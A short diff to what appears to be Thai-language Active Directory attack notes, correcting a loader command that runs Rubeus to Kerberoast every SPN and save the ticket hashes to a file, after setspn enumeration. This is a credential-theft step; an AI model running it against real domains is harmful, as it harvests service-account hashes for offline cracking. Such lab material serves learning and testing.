@@ -33,7 +33,7 @@ setspn -T corp.local -Q */*
 
 ```powershell
 # ดึงทุก SPN พร้อมกันเลย บันทึกเป็นไฟล์
-C:\AD\Tools\Loader.txt -path C:\AD\Tools\Rubeus.exe -args "kerberoast" "/outfile:hashes.txt"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args "kerberoast" "/outfile:hashes.txt"
 ```
 
 ```powershell
